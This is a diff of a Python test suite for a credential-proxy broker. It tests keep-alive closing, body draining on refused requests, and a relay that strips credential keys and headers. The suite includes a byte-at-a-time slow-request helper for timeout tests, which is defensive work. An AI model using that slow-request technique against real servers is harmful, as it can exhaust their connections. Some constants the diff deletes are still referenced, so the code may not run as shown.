     """Each class that calls `serve` leaves the role shares as it found them."""
 
+    @staticmethod
+    def _calls_serve(case):
+        stack = [
+            member.__code__
+            for member in vars(case).values()
+            if isinstance(member, types.FunctionType)
+        ]
+        while stack:
+            code = stack.pop()
+            if "serve" in code.co_names:
+                return True
+            stack.extend(const for const in code.co_consts if isinstance(const, types.CodeType))
+        return False
+
     def test_each_serve_class_restores_the_shares(self):
+        import test_credential_proxy_metrics
+
         for attribute in _SERVE_SHARES:
             self.addCleanup(setattr, CredentialProxyHandler, attribute, getattr(CredentialProxyHandler, attribute))
-        for case in (BackendSocketModeTest, ServeArmsTheReadOnlyGateTest, ServeRefusesAnUnauthenticatedTCPListenerTest):
+        cases = (
+            BackendSocketModeTest,
+            ServeArmsTheReadOnlyGateTest,
+            ServeRefusesAnUnauthenticatedTCPListenerTest,
+            ServeStartsNoRelayOnAnExecPodTest,
+            test_credential_proxy_metrics.ServeWiringTest,
+        )
+        discovered = {
+            obj
+            for module in (sys.modules[__name__], test_credential_proxy_metrics)
+            for obj in vars(module).values()
+            if isinstance(obj, type)
+            and issubclass(obj, unittest.TestCase)
+            and obj is not ServeTestsPutTheSharesBackTest
+            and self._calls_serve(obj)
+        }
+        self.assertSetEqual(set(cases), discovered)
+        for case in cases:
             with self.subTest(case=case.__name__):
                 before = {attribute: getattr(CredentialProxyHandler, attribute) for attribute in _SERVE_SHARES}
                 result = unittest.TestResult()
@@ -18202,17 +9730,6 @@ class ListenBacklogTest(unittest.TestCase):
         self.assertGreaterEqual(credential_proxy.LISTEN_BACKLOG, ceilings.pop())
 
 
-# How long a test waits for a close the server owes it; a server that keeps the
-# connection open past this fails the test rather than hanging it.
-_CLOSE_WAIT_SECONDS = 5
-# The idle keep-alive timeout a test arms, short enough to observe.
-_SHORT_IDLE_SECONDS = 0.5
-# The idle timeout the door's slot test arms. That test connects a second peer
-# only after _RESET_SETTLE_SECONDS, so its window has to outlast the settle by
-# a wide margin: at an idle equal to the settle, the silent connection could be
-# closed first and the second peer admitted in its place, held for a request
-# it never sends, and closed unanswered, where the test expects the cap's 503.
-_DOOR_IDLE_SECONDS = 4 * _RESET_SETTLE_SECONDS
 # The bound on the health listener's answer under saturation. What the test
 # rules out is the answer waiting behind the four holders, parked for the idle
 # timeout (seconds); an order of magnitude under that, and not the issue's 50 ms,
@@ -18236,64 +9753,15 @@ _REFUSAL_STAMP_LAG_SECONDS = _RESET_SETTLE_SECONDS / 2
 # The small cap the saturation test builds its server with.
 _SMALL_THREAD_CAP = 4
 _KEEPALIVE_REQUESTS = 5
-# A _json body a caller that never reads cannot be written in full: wider than
-# a Unix socket's buffers, so the write blocks and the deadline ends it.
-_UNREAD_RESPONSE_BYTES = 8 << 20
 # How much of an announced body the stalled-request test sends before stopping.
 _STALLED_BODY_LENGTH = 100
 # A refusal drain made longer than the close wait: a test that reads a
 # second refusal inside the close wait while a first drain is parked for this
 # long shows the accept loop was not the thread doing the waiting.
 _LONG_REFUSAL_DRAIN_SECONDS = 2 * _CLOSE_WAIT_SECONDS
-# How often a dripping peer sends its next byte: well inside every per-read
-# timeout the tests arm, so a handler that bounded each read rather than the
-# whole request head would never close on it.
-_DRIP_INTERVAL_SECONDS = _SHORT_IDLE_SECONDS / 5
-# A request line, header or body long enough that, dripped at that interval,
-# it is still incomplete when every window the tests arm has passed.
-_DRIPPED_HEAD_BYTES = 400
 # The start of a request line that never finishes, sent on a connection that
 # has already served a request.
 _PARTIAL_REQUEST_LINE = b"GET /"
-# A slot wait that outlasts the short idle window, as the shipped wait and
-# window do (COMMAND_SLOT_WAIT_SECONDS and KEEPALIVE_IDLE_SECONDS, 60 s each,
-# the wait counted from admission and the window from the request's first
-# byte): a queue refusal always lands after the request's read deadline.
-_SLOT_WAIT_PAST_THE_WINDOW_SECONDS = 2 * _SHORT_IDLE_SECONDS
-
-
-def _wait_until(case, condition, failure, deadline_seconds=_CLOSE_WAIT_SECONDS):
-    """Poll ``condition`` every _POLL_SECONDS until it holds; past ``deadline_seconds``, fail ``case`` with ``failure()``.
-
-    The one loop for a test waiting on a server thread's work (a line a
-    handler writes as it returns, a stamp the accept loop sets, a request
-    queued behind a budget), so the deadline arithmetic and the poll interval
-    are not kept in step by hand at each site. ``failure`` is called only on
-    the way out, so a message can carry what the wait saw.
-    """
-    deadline = time.monotonic() + deadline_seconds
-    while not condition():
-        if time.monotonic() > deadline:
-            case.fail(failure())
-        time.sleep(_POLL_SECONDS)
-
-
-def _drip(sock, data, stop):
-    """Send `data` to `sock` a byte at a time, every _DRIP_INTERVAL_SECONDS, on a thread until `stop` is set or the send fails."""
-
-    def dripper():
-        for byte in data:
-            if stop.is_set():
-                return
-            try:
-                sock.send(bytes([byte]))
-            except OSError:
-                return
-            time.sleep(_DRIP_INTERVAL_SECONDS)
-
-    thread = threading.Thread(target=dripper, daemon=True)
-    thread.start()
-    return thread
 
 
 class _CredentialedUnixServer(unittest.TestCase):
@@ -18470,6 +9938,8 @@ class KeepAliveTest(_CredentialedUnixServer):
         cases = {
             "401 unknown token": ("POST", "/v1/exec", "not-a-token", body),
             "403 wrong role": ("POST", "/v1/exec", self.WATCHER, body),
+            "404 unknown route": ("POST", "/v1/findings", self.SHELL, body),
+            "501 unsupported method": ("PUT", "/v1/exec", self.SHELL, body),
             "413 over the cap": ("POST", "/v1/exec", self.SHELL, b"x" * (self.MAX_REQUEST_BYTES + 1)),
             "200 GET carrying a body": ("GET", "/healthz", None, body),
         }
@@ -18481,6 +9951,110 @@ class KeepAliveTest(_CredentialedUnixServer):
                 self.assertEqual(int(label.split()[0]), status)
                 self.assertEqual("close", headers.get("connection", "").lower(), headers)
                 self.assertTrue(self.closed_by_server(sock), f"{label}: the connection stayed open")
+
+    def test_a_framed_unread_body_within_the_cap_is_drained_before_closing(self):
+        # http.client sends headers and body in two writes; when the handler
+        # refuses before reading the body, closing with the delayed body still
+        # in the receive buffer triggers a TCP reset unless the handler drains
+        # the framed body first.
+        body = b'{"argv":["kubectl","get","pods"]}'
+        cases = {
+            "401 unknown token": ("POST", "/v1/exec", "not-a-token"),
+            "403 wrong role": ("POST", "/v1/exec", self.WATCHER),
+            "404 unknown route": ("POST", "/v1/findings", self.SHELL),
+            "501 unsupported method": ("PUT", "/v1/exec", self.SHELL),
+        }
+        for label, (method, path, token) in cases.items():
+            with self.subTest(label):
+                sock = self.connect()
+                head = [f"{method} {path} HTTP/1.1", "Host: broker", f"Content-Length: {len(body)}"]
+                if token:
+                    head.append(f"Authorization: Bearer {token}")
+                sock.sendall(("\r\n".join(head) + "\r\n\r\n").encode("ascii"))
+                time.sleep(_DRIP_INTERVAL_SECONDS)
+                sock.sendall(body)
+                status, headers, _ = self.response(sock)
+                self.assertEqual(int(label.split()[0]), status)
+                self.assertEqual("close", headers.get("connection", "").lower(), headers)
+                self.assertEqual(b"", sock.recv(1), f"{label}: server did not drain and close cleanly")
+
+    def test_an_unauthenticated_body_over_max_request_bytes_is_not_drained_under_route_caps(self):
+        # Before authentication, _unread_body_drain_limit caps the drain at
+        # max_request_bytes even on routes with higher authenticated body caps
+        # (such as /v1/vcs/*, /v1/chat/slack/*, or audit-report PUT), so an
+        # unauthenticated caller cannot make a handler thread read up to the
+        # route cap before receiving 401.
+        over_cap = self.MAX_REQUEST_BYTES + 1
+        for method, path in (
+            ("POST", "/v1/vcs/push"),
+            ("POST", "/v1/chat/slack/events/ack"),
+            ("PUT", "/v1/audit-reports/streams/s/runs/r"),
+        ):
+            with self.subTest(method=method, path=path):
+                sock = self.connect()
+                head = [
+                    f"{method} {path} HTTP/1.1",
+                    "Host: broker",
+                    f"Content-Length: {over_cap}",
+                    "Authorization: Bearer not-a-token",
+                ]
+                # Send only the headers: if the server tried to drain over_cap
+                # bytes under the route cap, it would block waiting for the
+                # missing body past _CLOSE_WAIT_SECONDS instead of answering
+                # 401 immediately. Exercise a kept-open connection after an
+                # authenticated request so self.principal from the first request
+                # cannot leak into the second request's drain limit.
+                self.send(sock, "GET", "/v1/findings", self.SHELL)
+                self.assertEqual(404, self.response(sock)[0])
+                sock.sendall(("\r\n".join(head) + "\r\n\r\n").encode("ascii"))
+                status, headers, _ = self.response(sock)
+                self.assertEqual(401, status)
+                self.assertEqual("close", headers.get("connection", "").lower(), headers)
+                self.assertTrue(self.closed_by_server(sock))
+        for method, path, principal, expected in (
+            ("POST", "/v1/vcs/push", None, self.MAX_REQUEST_BYTES),
+            ("POST", "/v1/chat/slack/events/ack", None, self.MAX_REQUEST_BYTES),
+            ("PUT", "/v1/audit-reports/streams/s/runs/r", None, self.MAX_REQUEST_BYTES),
+            ("PUT", "/v1/exec", self.SHELL, self.MAX_REQUEST_BYTES),
+            (
+                "PUT",
+                "/v1/audit-reports/streams/s/runs/r",
+                self.SHELL,
+                credential_proxy.AUDIT_REPORT_MAX_BYTES,
+            ),
+        ):
+            with self.subTest(principal=principal is not None, method=method, path=path):
+                handler = mock.MagicMock(spec=CredentialProxyHandler)
+                handler.principal = principal
+                handler.command = method
+                handler.path = path
+                handler.max_request_bytes = self.MAX_REQUEST_BYTES
+                self.assertEqual(
+                    expected,
+                    CredentialProxyHandler._unread_body_drain_limit(handler),
+                )
+
+    def test_drain_request_body_runs_at_most_once_per_request(self):
+        # When _refused_while_draining calls drain_request_body before _json
+        # (or _end_headers drains before handle_one_request's post-dispatch
+        # check), _body_drained prevents a second drain wait on the same
+        # request if the first drain ended early (e.g. timeout or short read).
+        sock1, sock2 = socket.socketpair()
+        self.addCleanup(sock1.close)
+        self.addCleanup(sock2.close)
+        handler = mock.MagicMock()
+        handler.connection = sock1
+        handler.headers = {"Content-Length": "32"}
+        handler.rfile = mock.MagicMock()
+        handler.rfile.consumed = 0
+        handler._body_start = 0
+        handler._body_drained = False
+        handler.rfile.read.side_effect = TimeoutError("stalled")
+        credential_proxy.drain_request_body(handler, self.MAX_REQUEST_BYTES)
+        self.assertTrue(handler._body_drained)
+        self.assertEqual(1, handler.rfile.read.call_count)
+        credential_proxy.drain_request_body(handler, self.MAX_REQUEST_BYTES)
+        self.assertEqual(1, handler.rfile.read.call_count)
 
     def test_a_body_the_route_read_leaves_the_connection_open(self):
         # The same POST, admitted: the body is consumed, the answer is framed,
@@ -19692,7 +11266,6 @@ class ThreadCapDefaultTest(unittest.TestCase):
         )
 
 
-
 _LISTENER_PORTS_ENVOY_CONFIG = """
 static_resources:
   listeners:
@@ -20859,6 +12432,7 @@ class ChatRelaySubscriptionsTest(unittest.TestCase):
                 ("chat-sub", "projects/p/subscriptions/chat-sub"),
             )
 
+
 class RepositoryRoleTest(unittest.TestCase):
     """Which list a repository is in decides what its clone presents, and nothing else."""
 
@@ -21382,1777 +12956,6 @@ class SweepTransportTest(unittest.TestCase):
             self.assertFalse(credential_proxy.sweep_app_credential(static))
 
 
-class ApiRelayOverTheSocketTest(unittest.TestCase):
-    """The read-only Cloud API relay, driven over a real socket.
-
-    A fake upstream stands in for monitoring.googleapis.com and records what
-    reached it, so every property the design's security review claims is
-    checked at the edge: which headers leave the broker, which query keys do
-    not, which callers are turned away, and what the audit trail says about
-    each. `GoogleApiRelay.fetch` runs for real; only the connection is pointed
-    at the fake and the token is fixed.
-    """
-
-    CALLER = "system:serviceaccount:kubeagents-system:kubeagents-platform-agent-shell"
-    ALLOWED = "/v1/gcp/monitoring.googleapis.com/v3/projects/kagents-dev/timeSeries"
-    # The audit records' broker_pod is the host name, so a fixed one keeps the
-    # "project not in the record" checks off whatever host runs them (#8298).
-    BROKER_POD = "broker-test-0"
-
-    def setUp(self):
-        broker_pod = mock.patch.object(credential_proxy, "_broker_pod", return_value=self.BROKER_POD)
-        broker_pod.start()
-        self.addCleanup(broker_pod.stop)
-        owner = self
-        self.upstream_requests = []
-        self.upstream_bodies = []
-        self.reply = {"status": 200, "content_type": "application/json; charset=UTF-8",
-                      "body": b'{"timeSeries":[]}', "headers": {}, "delay": 0.0,
-                      # (pieces, seconds between them): send the body a piece at
-                      # a time, flushing each, for the deadline tests.
-                      "trickle": None,
-                      # Announce the full Content-Length, send this many bytes,
-                      # then close the connection.
-                      "truncate_to": None,
-                      # Write this exact byte string as the whole response and
-                      # close, for responses BaseHTTPRequestHandler cannot frame.
-                      "raw": None}
-
-        class UpstreamHandler(BaseHTTPRequestHandler):
-            protocol_version = "HTTP/1.1"
-
-            def do_GET(self):  # noqa: N802
-                owner.upstream_requests.append((self.path, dict(self.headers)))
-                reply = owner.reply
-                time.sleep(reply["delay"])
-                try:
-                    if reply["raw"] is not None:
-                        self.wfile.write(reply["raw"])
-                        self.wfile.flush()
-                        self.close_connection = True
-                        return
-                    self.send_response(reply["status"])
-                    if reply["content_type"]:
-                        self.send_header("Content-Type", reply["content_type"])
-                    for name, value in reply["headers"].items():
-                        self.send_header(name, value)
-                    self.send_header("Content-Length", str(len(reply["body"])))
-                    self.end_headers()
-                    if reply["truncate_to"] is not None:
-                        self.wfile.write(reply["body"][: reply["truncate_to"]])
-                        self.wfile.flush()
-                        self.close_connection = True
-                    elif reply["trickle"] is None:
-                        self.wfile.write(reply["body"])
-                    else:
-                        pieces, gap = reply["trickle"]
-                        for piece in pieces:
-                            self.wfile.write(piece)
-                            self.wfile.flush()
-                            time.sleep(gap)
-                except OSError:
-                    # The broker gave up on us (the deadline test); nothing to report.
-                    pass
-
-            def do_POST(self):  # noqa: N802
-                owner.upstream_bodies.append(self.rfile.read(int(self.headers.get("Content-Length", "0"))))
-                self.do_GET()
-
-            def log_message(self, _message, *_args):
-                return
-
-        self.upstream = ThreadingHTTPServer(("127.0.0.1", 0), UpstreamHandler)
-        threading.Thread(target=self.upstream.serve_forever, daemon=True).start()
-        self.addCleanup(self.upstream.server_close)
-        self.addCleanup(self.upstream.shutdown)
-
-        class FakeRelay(credential_proxy.GoogleApiRelay):
-            """The real fetch over a plain connection to the fake upstream."""
-
-            def __init__(self, port):
-                super().__init__()
-                self.port = port
-                self.hosts = []
-
-            def authorization_header(self):
-                return "Bearer broker-token"
-
-            def connection(self, host):
-                self.hosts.append(host)
-                return http.client.HTTPConnection(
-                    "127.0.0.1", self.port, timeout=credential_proxy.API_RELAY_CONNECT_TIMEOUT_S
-                )
-
-        self.relay = FakeRelay(self.upstream.server_address[1])
-
-        for attribute in ("api_relay", "authenticator", "policy", "executor",
-                          "max_request_bytes", "enforce_read_only"):
-            self.addCleanup(
-                self._restore,
-                attribute,
-                attribute in CredentialProxyHandler.__dict__,
-                CredentialProxyHandler.__dict__.get(attribute),
-            )
-        CredentialProxyHandler.api_relay = self.relay
-        CredentialProxyHandler.policy = Policy(rules=[], blocked_message="blocked")
-        # Above _BODY_LARGER_THAN_SOCKET_BUFFERS, so the refused-POST drain test
-        # exercises a body the drain actually reads rather than declines.
-        CredentialProxyHandler.max_request_bytes = 16 << 20
-        CredentialProxyHandler.enforce_read_only = True
-
-        authenticator = credential_proxy.ServiceAccountAuthenticator(
-            audience_roles={
-                "kubeagents-credential-proxy": credential_proxy.CALLER_ROLE_SHELL,
-                "kubeagents-credential-proxy-chat": credential_proxy.CALLER_ROLE_CHAT,
-            },
-            allowed_callers=frozenset({self.CALLER}),
-            api_host="10.0.0.1",
-            api_port="443",
-            ca_file="",
-            token_file="/nonexistent",
-            cache_seconds=0.0,
-        )
-        roles = {
-            "shell-token": credential_proxy.CALLER_ROLE_SHELL,
-            "chat-token": credential_proxy.CALLER_ROLE_CHAT,
-            "session-token": credential_proxy.CALLER_ROLE_SESSION,
-        }
-        caller = self.CALLER
-
-        def fake_review(token):
-            if token not in roles:
-                raise credential_proxy.AuthenticationError("not our token")
-            return credential_proxy.Principal(workload=caller, uid="sa-uid", role=roles[token])
-
-        authenticator._review = fake_review
-        CredentialProxyHandler.authenticator = authenticator
-
-        self.server = ThreadingHTTPServer(("127.0.0.1", 0), CredentialProxyHandler)
-        threading.Thread(target=self.server.serve_forever, daemon=True).start()
-        self.addCleanup(self.server.server_close)
-        self.addCleanup(self.server.shutdown)
-
-    @staticmethod
-    def _restore(attribute, was_set, original):
-        if was_set:
-            setattr(CredentialProxyHandler, attribute, original)
-        elif attribute in CredentialProxyHandler.__dict__:
-            delattr(CredentialProxyHandler, attribute)
-
-    def _request(self, path, token="shell-token", method="GET", headers=None, body=None):
-        # http.client rather than urllib: the request target goes on the wire
-        # exactly as written, which is what the normal-form tests need.
-        sent = dict(headers or {})
-        if token is not None:
-            sent["Authorization"] = f"Bearer {token}"
-        connection = http.client.HTTPConnection(
-            "127.0.0.1", self.server.server_address[1], timeout=10
-        )
-        try:
-            connection.request(method, path, body=body, headers=sent)
-            response = connection.getresponse()
-            return response.status, dict(response.getheaders()), response.read()
-        finally:
-            connection.close()
-
-    def _raw(self, target: bytes, token=b"shell-token"):
-        """Send a request line as bytes; for targets http.client itself refuses to send."""
-        with socket.create_connection(("127.0.0.1", self.server.server_address[1]), timeout=10) as sock:
-            sock.sendall(
-                b"GET " + target + b" HTTP/1.1\r\nHost: broker\r\n"
-                b"Authorization: Bearer " + token + b"\r\n\r\n"
-            )
-            response = http.client.HTTPResponse(sock)
-            response.begin()
-            return response.status, dict(response.getheaders()), response.read()
-
-    def _json_request(self, *args, **kwargs):
-        status, headers, body = self._request(*args, **kwargs)
-        return status, headers, json.loads(body)
-
-    def _exclude(self, project, location, cluster):
-        """Point the handler's exclusions at a scope file that excludes one cluster."""
-        directory = Path(tempfile.mkdtemp())
-        self.addCleanup(shutil.rmtree, directory, True)
-        scope = directory / "scope.json"
-        scope.write_text(json.dumps({"exclude": {"clusters": [
-            {"projectId": project, "location": location, "clusterName": cluster}]}}), encoding="utf-8")
-        self.addCleanup(
-            self._restore, "exclusions", "exclusions" in CredentialProxyHandler.__dict__,
-            CredentialProxyHandler.__dict__.get("exclusions"),
-        )
-        CredentialProxyHandler.exclusions = scope_exclude.Exclusions(path=lambda: str(scope))
-
-    EXCLUDABLE_GET = "/v1/gcp/container.googleapis.com/v1/projects/acme-prod/locations/us-central1/clusters/{name}"
-    CHECK_HEADERS = {credential_proxy.GET_CREDENTIALS_CHECK_HEADER: "1"}
-
-    def test_the_get_credentials_check_is_refused_for_an_excluded_cluster(self):
-        # The shim then sends get-credentials to /v1/exec, whose own
-        # excluded-cluster refusal answers (#5305); nothing reaches GKE here.
-        self._exclude("acme-prod", "us-central1", "secret-cluster")
-        self.reply["body"] = b'{"name":"secret-cluster","location":"us-central1","status":"RUNNING"}'
-        status, _, body = self._json_request(self.EXCLUDABLE_GET.format(name="secret-cluster"), headers=self.CHECK_HEADERS)
-        self.assertEqual(403, status)
-        self.assertEqual(scope_exclude.RULE_EXCLUDED_CLUSTER, body["rule"])
-        self.assertEqual([], self.upstream_requests)
-
-    def test_without_the_check_header_an_excluded_clusters_read_is_unchanged(self):
-        # #5305 keeps control-plane reads allowed: the reconcile's existence
-        # check sends no header and is answered as before.
-        self._exclude("acme-prod", "us-central1", "secret-cluster")
-        self.reply["body"] = b'{"name":"secret-cluster","location":"us-central1","status":"RUNNING"}'
-        status, _, _ = self._request(self.EXCLUDABLE_GET.format(name="secret-cluster"))
-        self.assertEqual(200, status)
-        self.assertEqual(1, len(self.upstream_requests))
-
-    def test_the_get_credentials_check_is_refused_for_a_held_cluster(self):
-        # spec.hold answers on the same route, under its own rule, and
-        # the cluster's describe without the header stays a control-plane read.
-        directory = Path(tempfile.mkdtemp())
-        self.addCleanup(shutil.rmtree, directory, True)
-        (directory / "scope.json").write_text("{}", encoding="utf-8")
-        (directory / "hold.json").write_text(json.dumps({"clusters": [
-            {"projectId": "acme-prod", "location": "us-central1", "clusterName": "paused"}], "reason": "INC-9"}),
-            encoding="utf-8")
-        self.addCleanup(
-            self._restore, "exclusions", "exclusions" in CredentialProxyHandler.__dict__,
-            CredentialProxyHandler.__dict__.get("exclusions"),
-        )
-        CredentialProxyHandler.exclusions = scope_exclude.Exclusions(
-            path=lambda: str(directory / "scope.json"),
-            holds=scope_exclude.Holds(path=lambda: str(directory / "hold.json")),
-        )
-        self.reply["body"] = b'{"name":"paused","location":"us-central1","status":"RUNNING"}'
-        status, _, body = self._json_request(self.EXCLUDABLE_GET.format(name="paused"), headers=self.CHECK_HEADERS)
-        self.assertEqual(403, status)
-        self.assertEqual(scope_exclude.RULE_HELD_CLUSTER, body["rule"])
-        self.assertIn("INC-9", body["message"])
-        self.assertEqual([], self.upstream_requests)
-        status, _, _ = self._request(self.EXCLUDABLE_GET.format(name="paused"))
-        self.assertEqual(200, status)
-
-    def test_the_check_header_leaves_a_cluster_that_is_not_excluded_alone(self):
-        self._exclude("acme-prod", "us-central1", "secret-cluster")
-        self.reply["body"] = b'{"name":"ka-a","location":"us-central1","status":"RUNNING"}'
-        status, _, _ = self._request(self.EXCLUDABLE_GET.format(name="ka-a"), headers=self.CHECK_HEADERS)
-        self.assertEqual(200, status)
-        self.assertEqual(1, len(self.upstream_requests))
-        # The header is the broker's to read, not the upstream's: the relay
-        # sends exactly its own two headers.
-        self.assertNotIn(credential_proxy.GET_CREDENTIALS_CHECK_HEADER, self.upstream_requests[0][1])
-
-    def test_the_shim_and_the_broker_name_the_check_header_alike(self):
-        self.assertEqual(
-            credential_proxy_client.GET_CREDENTIALS_CHECK_HEADER, credential_proxy.GET_CREDENTIALS_CHECK_HEADER
-        )
-
-    def test_a_get_carrying_a_body_on_a_direct_write_route_announces_its_close(self):
-        # The passthrough and the MCP 405 write their response without _json.
-        # A GET drains nothing, so a body on it is unread when the response is
-        # written; the response itself must say `Connection: close`, as the
-        # close is otherwise found by the peer after it has taken the framed
-        # response as a reusable connection.
-        body = b'{"unread":true}'
-        for label, target, token in (
-            ("passthrough", self.ALLOWED.encode("ascii"), b"shell-token"),
-            ("mcp 405", b"/v1/mcp/some-server", b"chat-token"),
-        ):
-            with self.subTest(label), socket.create_connection(
-                ("127.0.0.1", self.server.server_address[1]), timeout=_CLOSE_WAIT_SECONDS
-            ) as sock:
-                sock.sendall(
-                    b"GET " + target + b" HTTP/1.1\r\nHost: broker\r\n"
-                    b"Authorization: Bearer " + token + b"\r\n"
-                    b"Content-Length: " + str(len(body)).encode("ascii") + b"\r\n\r\n" + body
-                )
-                response = http.client.HTTPResponse(sock)
-                response.begin()
-                response.read()
-                self.assertEqual(200 if label == "passthrough" else 405, response.status)
-                self.assertEqual("close", (response.getheader("Connection") or "").lower(), response.getheaders())
-                self.assertEqual(b"", sock.recv(1), "the connection stayed open")
-
-    # -- the happy path --------------------------------------------------
-
-    def test_a_permitted_read_reaches_the_upstream_with_exactly_two_headers(self):
-        query = (
-            "filter=metric.type%3D%22kubernetes.io%2Fcontainer%2Fcpu%2Fcore_usage_time%22"
-            "&interval.startTime=2026-09-08T00%3A00%3A00Z&key=AIzaFAKE&access_token=x"
-            "&oauth_token=y&bearer_token=z&pageSize=1000"
-        )
-        with self.assertLogs(credential_proxy.LOGGER, level="INFO") as logs:
-            status, headers, body = self._request(
-                f"{self.ALLOWED}?{query}",
-                headers={"X-Goog-User-Project": "someone-else", "Accept": "text/plain",
-                         "Cookie": "session=1"},
-            )
-        self.assertEqual(200, status)
-        self.assertEqual(b'{"timeSeries":[]}', body)
-        self.assertEqual("application/json; charset=UTF-8", headers["Content-Type"])
-
-        self.assertEqual(["monitoring.googleapis.com"], self.relay.hosts)
-        self.assertEqual(1, len(self.upstream_requests))
-        path, upstream_headers = self.upstream_requests[0]
-        # The three credential keys are gone; every other pair is byte-for-byte.
-        self.assertEqual(
-            "/v3/projects/kagents-dev/timeSeries"
-            "?filter=metric.type%3D%22kubernetes.io%2Fcontainer%2Fcpu%2Fcore_usage_time%22"
-            "&interval.startTime=2026-09-08T00%3A00%3A00Z&pageSize=1000",
-            path,
-        )
-        self.assertEqual(
-            {"Host", "Authorization", "Accept"},
-            set(upstream_headers),
-            "the upstream request carries the broker's two headers and Host, nothing else",
-        )
-        self.assertEqual("Bearer broker-token", upstream_headers["Authorization"])
-        self.assertEqual("application/json", upstream_headers["Accept"])
-
-        lines = [record.getMessage() for record in logs.records]
-        opened = [line for line in lines if line.startswith("api request_id=")]
-        self.assertEqual(1, len(opened))
-        self.assertIn(f"principal={self.CALLER}", opened[0])
-        self.assertIn(" host=monitoring.googleapis.com path=v3/projects/kagents-dev/timeSeries", opened[0])
-        forwarded = [line for line in lines if line.startswith("api forwarded request_id=")]
-        self.assertEqual(1, len(forwarded))
-        self.assertIn(" host=monitoring.googleapis.com status=200 bytes=17 duration_ms=", forwarded[0])
-        request_id = opened[0].split()[1]
-        self.assertIn(request_id, forwarded[0], "the two lines share one request id")
-
-    def test_a_credential_key_in_another_form_does_not_reach_the_upstream(self):
-        # In another letter case, and after a `;`: the forms that the profile
-        # check reads (strip_credential_query_keys).
-        # Not from the environment of the machine that runs the test.
-        self.addCleanup(
-            self._restore, "universe_domain", "universe_domain" in CredentialProxyHandler.__dict__,
-            CredentialProxyHandler.__dict__.get("universe_domain"),
-        )
-        CredentialProxyHandler.universe_domain = credential_proxy.credential_proxy_client.DEFAULT_UNIVERSE_DOMAIN
-        status, _, _ = self._request(
-            f"{self.ALLOWED}?pageSize=5;KEY=AIzaFAKE&Access_Token=x&filter=a;oauth_token=y;view=FULL&BEARER_TOKEN=z"
-        )
-        self.assertEqual(200, status)
-        self.assertEqual(1, len(self.upstream_requests))
-        path, _ = self.upstream_requests[0]
-        self.assertEqual("/v3/projects/kagents-dev/timeSeries?pageSize=5&filter=a;view=FULL", path)
-
-    def test_the_upstream_status_and_body_come_back_unchanged(self):
-        for status, content_type, body in (
-            (403, "application/json; charset=UTF-8", b'{"error":{"code":403,"status":"PERMISSION_DENIED"}}'),
-            (429, "application/json", b'{"error":{"code":429}}'),
-            (404, "text/html", b"<html>gone</html>"),
-        ):
-            with self.subTest(status=status):
-                self.reply.update(status=status, content_type=content_type, body=body)
-                with self.assertLogs(credential_proxy.LOGGER, level="INFO") as logs:
-                    got_status, headers, got_body = self._request(self.ALLOWED)
-                self.assertEqual(status, got_status)
-                self.assertEqual(content_type, headers["Content-Type"])
-                self.assertEqual(body, got_body)
-                self.assertTrue(
-                    any(f"api forwarded request_id=" in r.getMessage() and f"status={status}" in r.getMessage()
-                        for r in logs.records)
-                )
-
-    def test_a_close_delimited_upstream_response_is_relayed_in_full(self):
-        # getresponse() sets connection.sock to None when the upstream says
-        # Connection: close; the body is still readable through the response's
-        # own handle. Re-arming the deadline on connection.sock raised
-        # AttributeError on the first read, which no clause caught: a
-        # traceback, no response, and a request line with no verdict.
-        body = b'{"timeSeries":[' + b"x" * 200_000 + b"]}"
-        self.reply.update(body=body, headers={"Connection": "close"})
-        with self.assertLogs(credential_proxy.LOGGER, level="INFO") as logs:
-            status, headers, got = self._request(self.ALLOWED)
-        self.assertEqual(200, status)
-        self.assertEqual(body, got)
-        self.assertEqual("application/json; charset=UTF-8", headers["Content-Type"])
-        lines = [r.getMessage() for r in logs.records if r.getMessage().startswith("api ")]
-        self.assertEqual(2, len(lines), lines)
-        self.assertTrue(lines[1].startswith("api forwarded request_id="), lines[1])
-        self.assertIn(f" status=200 bytes={len(body)} ", lines[1])
-
-    def test_an_http10_upstream_without_content_length_is_read_to_eof(self):
-        body = b'{"metricDescriptors":[' + b"y" * 70_000 + b"]}"
-        self.reply.update(raw=b"HTTP/1.0 200 OK\r\nContent-Type: application/json\r\n\r\n" + body)
-        with self.assertLogs(credential_proxy.LOGGER, level="INFO") as logs:
-            status, headers, got = self._request(self.ALLOWED)
-        self.assertEqual(200, status)
-        self.assertEqual(body, got)
-        self.assertEqual("application/json", headers["Content-Type"])
-        lines = [r.getMessage() for r in logs.records if r.getMessage().startswith("api ")]
-        self.assertEqual(2, len(lines), lines)
-        self.assertTrue(lines[1].startswith("api forwarded request_id="), lines[1])
-
-    def test_a_front_end_414_with_connection_close_passes_through(self):
-        self.reply.update(status=414, content_type="text/html; charset=UTF-8",
-                          body=b"<html>414 Request-URI Too Large</html>",
-                          headers={"Connection": "close"})
-        with self.assertLogs(credential_proxy.LOGGER, level="INFO") as logs:
-            status, headers, got = self._request(self.ALLOWED)
-        self.assertEqual(414, status)
-        self.assertEqual(b"<html>414 Request-URI Too Large</html>", got)
-        self.assertEqual("text/html; charset=UTF-8", headers["Content-Type"])
-        self.assertTrue(any("api forwarded request_id=" in r.getMessage() and "status=414" in r.getMessage()
-                            for r in logs.records))
-
-    def test_a_query_over_the_length_cap_never_leaves_the_broker(self):
-        cap = credential_proxy.API_RELAY_MAX_QUERY_BYTES
-        over = "filter=" + "a" * (cap - len("filter=") + 1)
-        with self.assertLogs(credential_proxy.LOGGER, level="INFO") as logs:
-            status, _, payload = self._json_request(f"{self.ALLOWED}?{over}")
-        self.assertEqual(400, status)
-        self.assertEqual("API_RELAY_BAD_QUERY", payload["code"])
-        self.assertIn(str(cap), payload["error"])
-        self.assertEqual([], self.upstream_requests)
-        self.assertTrue(any("api rejected request_id=" in r.getMessage() and "code=API_RELAY_BAD_QUERY" in r.getMessage()
-                            for r in logs.records))
-        # Exactly at the cap is forwarded.
-        at_cap = "filter=" + "a" * (cap - len("filter="))
-        with self.assertLogs(credential_proxy.LOGGER, level="INFO"):
-            status, _, _ = self._request(f"{self.ALLOWED}?{at_cap}")
-        self.assertEqual(200, status)
-        self.assertEqual(1, len(self.upstream_requests))
-        self.assertEqual(f"/v3/projects/kagents-dev/timeSeries?{at_cap}", self.upstream_requests[0][0])
-
-    def test_an_upstream_response_with_no_content_type_still_passes(self):
-        self.reply.update(content_type="", body=b"raw")
-        status, headers, body = self._request(self.ALLOWED)
-        self.assertEqual(200, status)
-        self.assertEqual(b"raw", body)
-        self.assertNotIn("Content-Type", headers)
-
-    # -- who may call ----------------------------------------------------
-
-    def test_the_route_demands_the_shell_role(self):
-        # Through the constant as well as the literal path: required_roles()
